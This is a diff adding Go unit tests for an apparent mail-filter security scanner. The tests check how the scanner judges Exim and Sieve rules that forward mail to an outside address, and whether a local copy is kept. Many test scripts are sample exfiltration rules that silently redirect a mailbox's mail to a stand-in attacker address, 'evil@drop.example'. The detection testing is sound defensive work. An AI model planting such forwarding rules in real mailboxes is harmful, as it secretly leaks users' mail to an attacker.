@@ -122,6 +122,126 @@ func TestSieveForwardCopyDependsOnTheWholeScript(t *testing.T) {
 	}
 }
 
+// Splitting a rule into several that handle the same mail changes nothing for
+// Exim, so it changes nothing in the verdict.
+func TestForwardIsJudgedWithTheRulesForTheSameMail(t *testing.T) {
+	const (
+		x     = "$h_subject: contains x"
+		fwd   = "if " + x + " then deliver evil@drop.example "
+		own   = "save $home/mail/example.com/bob/ endif "
+		sam   = "deliver sam@example.com endif "
+		first = "endif if " + x + " then "
+		lost  = "exfil lost"
+		kept  = "exfil kept"
+		plain = "forwarder"
+	)
+	local := map[string]bool{"example.com": true}
+	mb := filterMailbox{localPart: "bob", domain: "example.com", home: "/home/u"}
+	verdict := func(rules []filterRule) string {
+		for _, f := range scoreFilterRules(rules, mb, local, nil) {
+			switch {
+			case f.dest != "evil@drop.example":
+			case f.kind != "exfil":
+				return f.kind
+			case f.partialCopy:
+				return "exfil kept in part"
+			case f.retainsLocalCopy:
+				return kept
+			default:
+				return lost
+			}
+		}
+		return "nothing"
+	}
+	for script, want := range map[string]string{
+		// One rule.
+		fwd + sam:     lost,
+		fwd + own:     kept,
+		fwd + "endif": plain,
+		// The same in two rules, in either order.
+		fwd + first + sam: lost,
+		fwd + first + own: kept,
+		fwd + first + "deliver bob@example.com endif":                                      kept,
+		fwd + first + "save /home/u/other endif":                                           lost,
+		fwd + first + "save /dev/null endif":                                               lost,
+		"if " + x + " then " + sam + fwd + "endif":                                         lost,
+		"if " + x + " then " + own + fwd + "endif":                                         kept,
+		"if " + x + " and $h_to: contains y then deliver evil@drop.example " + first + sam: lost,
+		// A rule that may always run handles the same mail too.
+		fwd + "endif if first_delivery then " + sam:                                          lost,
+		fwd + "endif if not $h_subject: is zz then " + sam:                                   lost,
+		fwd + "endif if $h_subject: is zz then finish else " + sam:                           lost,
+		fwd + `endif if $h_from: contains "@" then ` + own:                                   kept,
+		"if not " + x + " then deliver evil@drop.example endif if not " + x + " then " + own: kept,
+		// The copy is not certain.
+		fwd + "endif if " + x + " and first_delivery then " + own:                                                                                lost,
+		fwd + "endif if $h_subject: CONTAINS X then " + own:                                                                                      lost,
+		fwd + `endif if $h_subject: contains "x" then ` + own:                                                                                    lost,
+		"if $n1 is 0 then deliver evil@drop.example add 1 to n1 endif if $n1 is 0 then " + own:                                                   lost,
+		"if delivered or " + x + " then " + own + "deliver sam@example.com if delivered or " + x + " then deliver evil@drop.example endif":       lost,
+		"if $h_to: is y then finish elif " + x + " then deliver evil@drop.example endif if $h_from: is z then finish elif " + x + " then " + own: lost,
+		// Another rule stops the filter before the copy.
+		fwd + "endif if $h_to: contains y then seen finish endif if " + x + " then " + own: lost,
+		// The second rule never runs for this mail.
+		fwd + "finish " + first + sam:      plain,
+		fwd + "finish " + first + own:      plain,
+		fwd + "elif " + x + " then " + sam: plain,
+		// Rules for other mail, such as cPanel writes them.
+		fwd + "endif if $h_subject: contains y then " + sam:                                                                plain,
+		fwd + "endif if $h_from: contains x then " + own:                                                                   plain,
+		fwd + "endif if error_message then " + own:                                                                         plain,
+		fwd + "endif if error_message then " + sam:                                                                         plain,
+		"if $h_from: contains z and " + x + " then deliver evil@drop.example endif if " + x + " then " + own:               kept,
+		"if " + x + " and first_delivery and " + x + " then deliver evil@drop.example endif if first_delivery then " + own: kept,
+		// "and" binds before "or", so the mail need not be from z.
+		"if " + x + " or $h_to: is y and $h_from: is z then deliver evil@drop.example endif if $h_from: is z then " + own: plain,
+		fwd + "endif if $h_from: does not contain example.com then " + own:                                                plain,
+		fwd + "endif if $h_from: does not contain example.com then save /dev/null endif":                                  plain,
+		fwd + "endif if not first_delivery and error_message then finish endif":                                           plain,
+	} {
+		if got := verdict(mustParseEximFilter(t, script)); got != want {
+			t.Errorf("%s: %s, want %s", script, got, want)
+		}
+	}
+	const (
+		sx    = `if header :contains "Subject" "x" { `
+		sieve = sx + `redirect "evil@drop.example"; } `
+	)
+	for script, want := range map[string]string{
+		sieve:                                plain,
+		sieve + sx + `keep; }`:               kept,
+		sieve + sx + `fileinto "Archive"; }`: kept,
+		`if allof (header :contains "Subject" "x", header :is "To" "y") { redirect "evil@drop.example"; } ` + sx + `keep; }`: kept,
+		`if anyof (header :contains "Subject" "x", header :is "To" "y") { redirect "evil@drop.example"; } ` + sx + `keep; }`: plain,
+		sieve + sx + `redirect "sam@example.com"; }`:                                                                            lost,
+		sieve + `if header :contains "Subject" "X" { keep; }`:                                                                   lost,
+		sieve + `if header :contains "Subject" "y" { keep; }`:                                                                   plain,
+		`if hasflag "x" { redirect "evil@drop.example"; } if hasflag "x" { keep; }`:                                             lost,
+		`if header :contains "Subject" "${v}" { redirect "evil@drop.example"; } if header :contains "Subject" "${v}" { keep; }`: lost,
+	} {
+		rules, err := parseSieveFilter(script)
+		if err != nil {
+			t.Fatal(err)
+		}
+		if got := verdict(rules); got != want {
+			t.Errorf("%s: %s, want %s", script, got, want)
+		}
+	}
+}
+
+// The forward keeps the mailbox's copy by itself, so a doubtful second copy does
+// not take it off the known list.
+func TestKnownCopyForwardStaysKnownBesideAFolderRule(t *testing.T) {
+	rules, err := parseSieveFilter(`if header :contains "Subject" "x" { redirect :copy "boss@partner.example"; } ` +
+		`if allof (header :contains "Subject" "x", not header :is "To" "y") { fileinto "Archive"; }`)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if got := scoreFilterRules(rules, filterMailbox{localPart: "bob", domain: "example.com"}, nil, []string{"bob@example.com: boss@partner.example"}); len(got) != 0 {
+		t.Fatalf("findings = %+v, want none", got)
+	}
+}
+
 // Where such an address leads is not certain, so it cannot be compared across
 // mailboxes, and the forward is not taken for the owner's own.
 func TestForwardToAnAddressThatIsNotPlainStaysCritical(t *testing.T) {
